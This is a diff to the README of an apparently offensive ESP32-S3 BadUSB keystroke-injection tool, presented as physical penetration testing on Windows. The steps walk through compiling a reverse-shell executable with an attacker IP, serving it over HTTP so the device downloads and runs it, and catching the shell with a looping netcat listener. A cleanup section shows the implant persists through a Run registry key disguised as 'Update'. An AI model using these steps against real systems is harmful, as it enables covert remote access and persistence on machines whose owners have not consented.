@@ -14,30 +14,31 @@ ESP32 S3 BadUSB payload for physical penetration testing on Windows 10/11. No SD
 
 1. Compile `shell.c` with your attacker IP:
    `x86_64-w64-mingw32-gcc shell.c -o shell2.exe -lws2_32 -mwindows -s`
-
-2. Serve `shell2.exe` from the `badusb` folder (`shell2.exe` must be inside this folder):
-   `cd badusb && python3 -m http.server 8000`
-
+2. Serve `shell2.exe` from the `badusb` folder:
+   `cd badusb`
+   `python3 -m http.server 8000`
+   (`shell2.exe` must be inside the folder you run the HTTP server from, because `src/main.cpp` downloads `http://<attacker-ip>:8000/shell2.exe`.)
 3. Start looping listener:
    `while true; do nc -lvnp 4444; done`
-
 4. Replace `172.16.0.4` in `src/main.cpp` with your attacker IP.
-
 5. Flash matching layout env:
    `pio run -e esp32s3_us -t clean && pio run -e esp32s3_us -t upload`
    (or `esp32s3_fr_legacy` / `esp32s3_fr_standard`)
-
    Layouts: `esp32s3_us` (QWERTY), `esp32s3_fr_legacy` (French AZERTY legacy), `esp32s3_fr_standard` (currently maps to legacy).
-
-   **Note:** French AZERTY Standard (AFNOR NF Z71-300) is not fully working at the moment—`esp32s3_fr_standard` currently falls back to legacy AZERTY.
-
 6. Plug ESP32 into target, don't touch keyboard/mouse, wait ~45s, watch listener. Reboot + logon reconnects in ~10–30s.
+7. Cleanup on target:
+   ```powershell
+   Stop-Process -Name shell2,shell -Force -ErrorAction SilentlyContinue
+   Remove-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'Update' -ErrorAction SilentlyContinue
+   Remove-Item "$env:APPDATA\Microsoft\shell2.exe","$env:APPDATA\Microsoft\shell.exe" -Force -ErrorAction SilentlyContinue
+   certutil -urlcache * delete
+   ```
 
-7. Cleanup on target (run each line in PowerShell):
-   `Stop-Process -Name shell2,shell -Force -ErrorAction SilentlyContinue`
-   `Remove-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'Update' -ErrorAction SilentlyContinue`
-   `Remove-Item "$env:APPDATA\Microsoft\shell2.exe","$env:APPDATA\Microsoft\shell.exe" -Force -ErrorAction SilentlyContinue`
-   `certutil -urlcache * delete`
+
+
+> **Note:** French AZERTY Standard (AFNOR NF Z71-300) is not fully working at the moment—the `esp32s3_fr_standard` environment currently maps to legacy AZERTY and may produce incorrect digits/punctuation on true AFNOR-configured machines.
+
+
 
 ## Legal Disclaimer
 
